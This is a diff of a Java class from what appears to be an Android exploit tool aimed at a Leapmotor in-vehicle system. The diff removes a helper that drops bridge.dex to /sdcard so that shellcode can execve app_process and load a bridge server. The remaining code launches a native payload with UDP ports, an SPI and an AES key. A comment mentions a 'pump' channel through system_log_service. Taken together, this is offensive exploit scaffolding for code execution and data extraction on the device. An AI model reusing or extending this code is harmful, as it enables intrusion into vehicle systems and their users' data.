@@ -117,10 +117,7 @@ public final class DfExecutor {
 
             // 7. 调 native
             r.nativePath = resolveNativePath(ctx);
-            // ★ 关键：binder 变体的 shellcode 要 execve app_process 加载
-            //   CLASSPATH=/sdcard/bridge.dex 里的 df.c11.BridgeServer
-            //   所以必须先把这个 dex 释放到 /sdcard/bridge.dex
-            prepareBridgeDex(ctx);
+            // 旧 BridgeServer/bridge.dex（通道3）已废弃并移除；当前 pump 用 dfx + system_log_service，不再需要 dex。
             if (doRun && r.nativePath != null) {
                 r.dfxOut = runNative(r.nativePath, r.encapPort, r.senderPort,
                         r.spi, r.aesKeyHex);
@@ -133,41 +130,6 @@ public final class DfExecutor {
         }
         r.detail = log.toString();
         return r;
-    }
-
-    /**
-     * ★ 释放 bridge.dex 到 /sdcard/bridge.dex。
-     *
-     * <p>binder 变体的 shellcode 执行：</p>
-     * <pre>
-     *   execve("/system/bin/app_process",
-     *     {"app_process", "/system", "df.c11.BridgeServer", NULL},
-     *     {"CLASSPATH=/sdcard/bridge.dex", NULL})
-     * </pre>
-     *
-     * <p>所以必须让 /sdcard/bridge.dex 存在且可读（leapmotor 域有
-     * media_rw_data_file 读权限）。</p>
-     */
-    private static void prepareBridgeDex(Context ctx) {
-        try {
-            // /sdcard 已存在？直接检查
-            File dst = new File("/sdcard/bridge.dex");
-            if (dst.exists() && dst.length() > 0) {
-                Logger.info(TAG, "bridge.dex 已存在: " + dst.length() + " B");
-                return;
-            }
-            // 从 assets 释放
-            java.io.InputStream is = ctx.getAssets().open("bridge.dex");
-            java.io.FileOutputStream os = new java.io.FileOutputStream(dst);
-            byte[] buf = new byte[8192];
-            int n;
-            while ((n = is.read(buf)) > 0) os.write(buf, 0, n);
-            is.close();
-            os.close();
-            Logger.info(TAG, "bridge.dex 已释放: " + dst.length() + " B -> " + dst);
-        } catch (Throwable t) {
-            Logger.warn(TAG, "bridge.dex 释放失败: " + t);
-        }
     }
 
     /** 探测一个空闲 UDP 端口（对齐 SilentService 的 DatagramSocket 用法） */
